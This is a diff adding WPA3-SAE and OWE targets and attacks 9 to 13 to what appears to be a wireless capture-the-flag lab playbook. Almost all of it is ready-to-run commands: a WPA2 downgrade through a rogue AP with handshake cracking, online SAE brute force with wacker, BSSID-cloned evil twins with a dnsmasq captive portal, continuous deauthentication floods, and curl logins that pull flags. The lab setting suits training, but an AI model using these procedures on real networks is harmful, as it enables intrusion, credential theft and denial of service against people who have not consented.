@@ -55,6 +55,23 @@ TARGETS
   Gateway: 10.0.4.1
   Hint: hostapd-wpe for EAP-TLS impersonation (client has no CA validation)
 
+--- Network 6: WPA3-SAE (Advanced) ---
+  SSID: CorpNet-WPA3
+  BSSID: dc:a6:32:f1:5a:05
+  Security: WPA3-SAE Transition Mode (WPA2-PSK + SAE)
+  Channel: 2
+  Gateway: 10.0.5.1
+  Hint: Transition mode enables downgrade, online brute-force, collider evil twin
+
+--- Network 7: OWE (Advanced) ---
+  SSID: CorpNet-Guest
+  BSSID (OWE): dc:a6:32:f1:5a:16 (hidden)
+  BSSID (Open): dc:a6:32:f1:5a:17 (visible)
+  Security: OWE Transition Mode (Dual-BSS)
+  Channel: 7
+  Gateway: 10.0.6.1
+  Hint: Clone open BSSID for evil twin, OWE transition mode attack
+
 =====================================================
 ATTACK 1: WPA2 HANDSHAKE CAPTURE + CRACK (CorpNet)
 =====================================================
@@ -351,6 +368,194 @@ ATTACK 8: PEAP RELAY (CorpNet-Secure) — Advanced
   dhclient wlan3
 
 =====================================================
+ATTACK 9: SAE DOWNGRADE (CorpNet-WPA3)
+=====================================================
+
+  # The AP runs in WPA3-SAE transition mode (WPA2-PSK + SAE).
+  # The client accepts both SAE and WPA-PSK with MFP optional.
+  # Create a WPA2-only rogue AP → client downgrades to WPA2-PSK.
+  # Capture the half-handshake and crack offline.
+
+--- 1. RECON ---
+  ip link set wlan1 down
+  iw dev wlan1 set type monitor
+  ip link set wlan1 up
+  airodump-ng -c 2 --bssid DC:A6:32:F1:5A:05 wlan1
+  # Note: client is connected via SAE or WPA-PSK
+
+--- 2. CREATE WPA2-ONLY ROGUE AP ---
+  cat > /tmp/sae-downgrade.conf <<EOF
+  interface=wlan2
+  driver=nl80211
+  ssid=CorpNet-WPA3
+  channel=2
+  hw_mode=g
+  wpa=2
+  wpa_passphrase=anything_goes_here
+  wpa_key_mgmt=WPA-PSK
+  rsn_pairwise=CCMP
+  EOF
+  ip link set wlan2 down
+  iw dev wlan2 set type managed
+  ip link set wlan2 up
+  hostapd /tmp/sae-downgrade.conf &
+
+--- 3. DEAUTH CLIENT FROM REAL AP ---
+  aireplay-ng -0 20 -a DC:A6:32:F1:5A:05 wlan1
+  # Client reconnects → sees WPA2-only rogue → sends WPA2 handshake
+
+--- 4. CAPTURE + CRACK ---
+  # Capture the handshake on wlan1 (monitor)
+  airodump-ng -c 2 -w /opt/loot/sae_capture wlan1
+  aircrack-ng -w /opt/wordlists/wpa3-wordlist.txt /opt/loot/sae_capture-01.cap
+
+--- 5. CONNECT ---
+  ip link set wlan1 down && iw dev wlan1 set type managed && ip link set wlan1 up
+  wpa_supplicant -i wlan1 -c <(wpa_passphrase "CorpNet-WPA3" "Butterfly7!") -B
+  dhclient wlan1
+  curl -c /tmp/c -b /tmp/c -L -X POST \
+    -d "username=admin&password=admin" http://10.0.5.1/login
+  curl -b /tmp/c http://10.0.5.1/dashboard | grep FLAG
+
+=====================================================
+ATTACK 10: SAE ONLINE BRUTE-FORCE (CorpNet-WPA3)
+=====================================================
+
+  # SAE (Dragonfly) prevents offline brute-force, but allows
+  # online authentication attempts. wacker automates this.
+
+--- 1. MANAGED MODE ---
+  ip link set wlan1 down
+  iw dev wlan1 set type managed
+  ip link set wlan1 up
+
+--- 2. RUN WACKER ---
+  wacker --wordlist /opt/wordlists/wpa3-wordlist.txt \
+    --interface wlan1 --bssid dc:a6:32:f1:5a:05 \
+    --ssid CorpNet-WPA3 --freq 2417
+
+  # freq 2417 = channel 2
+  # Wacker tries each password via SAE handshake
+
+--- 3. CONNECT ---
+  wpa_supplicant -i wlan1 -c <(wpa_passphrase "CorpNet-WPA3" "Butterfly7!") -B
+  dhclient wlan1
+
+=====================================================
+ATTACK 11: SAE COLLIDER EVIL TWIN (CorpNet-WPA3)
+=====================================================
+
+  # MAC collision attack: rogue AP with same BSSID as real AP
+  # but offering WPA2-only. Confuses clients, enables DoS +
+  # captive portal credential capture.
+
+--- 1. ROGUE AP WITH SAME BSSID ---
+  ip link set wlan2 down
+  iw dev wlan2 set type managed
+  ip link set wlan2 up
+  macchanger -m dc:a6:32:f1:5a:05 wlan2
+
+  cat > /tmp/sae-collider.conf <<EOF
+  interface=wlan2
+  driver=nl80211
+  ssid=CorpNet-WPA3
+  channel=2
+  hw_mode=g
+  # Open network — no encryption (captive portal)
+  EOF
+  hostapd /tmp/sae-collider.conf &
+
+--- 2. SET UP CAPTIVE PORTAL ---
+  ip addr add 10.0.5.1/24 dev wlan2
+  dnsmasq --interface=wlan2 --dhcp-range=10.0.5.10,10.0.5.100 \
+    --address=/#/10.0.5.1 --no-daemon &
+  python3 -m flask --app /app/app.py run --host=10.0.5.1 --port=80 &
+
+--- 3. DEAUTH + WAIT ---
+  ip link set wlan1 down && iw dev wlan1 set type monitor && ip link set wlan1 up
+  aireplay-ng -0 0 -a DC:A6:32:F1:5A:05 wlan1
+  # Continuous deauth forces client to our open rogue AP
+
+=====================================================
+ATTACK 12: OWE EVIL TWIN (CorpNet-Guest)
+=====================================================
+
+  # OWE transition mode has two BSSIDs:
+  #   dc:a6:32:f1:5a:16 — OWE (hidden)
+  #   dc:a6:32:f1:5a:17 — Open (visible)
+  # Clone the open BSSID and serve a captive portal.
+
+--- 1. CREATE OPEN ROGUE AP ---
+  ip link set wlan2 down
+  iw dev wlan2 set type managed
+  ip link set wlan2 up
+  macchanger -m dc:a6:32:f1:5a:17 wlan2
+
+  cat > /tmp/owe-evil.conf <<EOF
+  interface=wlan2
+  driver=nl80211
+  ssid=CorpNet-Guest
+  channel=7
+  hw_mode=g
+  # Open network — no OWE transition elements
+  EOF
+  hostapd /tmp/owe-evil.conf &
+
+--- 2. DHCP + CAPTIVE PORTAL ---
+  ip addr add 10.0.6.1/24 dev wlan2
+  dnsmasq --interface=wlan2 --dhcp-range=10.0.6.10,10.0.6.100 \
+    --address=/#/10.0.6.1 --no-daemon &
+  # Serve captive portal on 10.0.6.1
+
+--- 3. DEAUTH FROM REAL AP ---
+  ip link set wlan1 down && iw dev wlan1 set type monitor && ip link set wlan1 up
+  aireplay-ng -0 10 -a DC:A6:32:F1:5A:17 wlan1
+  # Client falls back to open rogue AP
+
+--- 4. ACCESS FLAG ---
+  # After capturing credentials from captive portal:
+  curl -c /tmp/c -b /tmp/c -L -X POST \
+    -d "username=admin&password=admin" http://10.0.6.1/login
+  curl -b /tmp/c http://10.0.6.1/dashboard | grep FLAG
+
+=====================================================
+ATTACK 13: OWE TRANSITION MODE ATTACK (CorpNet-Guest)
+=====================================================
+
+  # Advanced: clone both BSSIDs (OWE + Open) with modified
+  # transition mode elements pointing to our rogue AP.
+  # This captures clients that follow OWE transition.
+
+--- 1. CREATE DUAL-BSS ROGUE AP ---
+  cat > /tmp/owe-transition.conf <<EOF
+  interface=wlan2
+  driver=nl80211
+  bssid=dc:a6:32:f1:5a:16
+  ssid=CorpNet-Guest
+  channel=7
+  hw_mode=g
+  # Rogue OWE BSS — actually open (no key exchange)
+  EOF
+  hostapd /tmp/owe-transition.conf &
+
+--- 2. SEPARATE OPEN BSS ---
+  ip link set wlan3 down && iw dev wlan3 set type managed && ip link set wlan3 up
+  macchanger -m dc:a6:32:f1:5a:17 wlan3
+  cat > /tmp/owe-open.conf <<EOF
+  interface=wlan3
+  driver=nl80211
+  ssid=CorpNet-Guest
+  channel=7
+  hw_mode=g
+  EOF
+  hostapd /tmp/owe-open.conf &
+
+--- 3. DEAUTH + CAPTURE ---
+  ip link set wlan1 down && iw dev wlan1 set type monitor && ip link set wlan1 up
+  aireplay-ng -0 0 -a DC:A6:32:F1:5A:16 -c FF:FF:FF:FF:FF:FF wlan1
+  # Clients that follow transition mode reconnect to our rogue
+
+=====================================================
 INTERFACE MODE SWITCHING
 =====================================================
 
@@ -398,11 +603,13 @@ USEFUL COMMANDS
 TOOLS AVAILABLE
 =====================================================
 
-  WiFi:      aircrack-ng suite, hcxdumptool, hcxtools, reaver, mdk4
-  Enterprise: hostapd-mana, asleap, wpa_sycophant, air-hammer
-  Cracking:  hashcat, john, aircrack-ng
-  Analysis:  Wireshark, tshark, tcpdump, nmap
-  Network:   wpa_supplicant, hostapd, dnsmasq, macchanger
-  Misc:      curl, wget, tmux, python3
+  WiFi:       aircrack-ng suite, hcxdumptool, hcxtools, reaver, mdk4
+  WPA3:       wacker (SAE brute-force), wifi-framework (SAE DoS)
+  Enterprise: hostapd-mana, asleap, wpa_sycophant, air-hammer, eaphammer
+  Cracking:   hashcat, john, aircrack-ng
+  Analysis:   Wireshark, tshark, tcpdump, nmap
+  Network:    wpa_supplicant, hostapd, dnsmasq, macchanger
+  Wordlists:  /opt/wordlists/ (rockyou-top10k, wep-keys, enterprise, wpa3)
+  Misc:       curl, wget, tmux, python3
 
 =====================================================
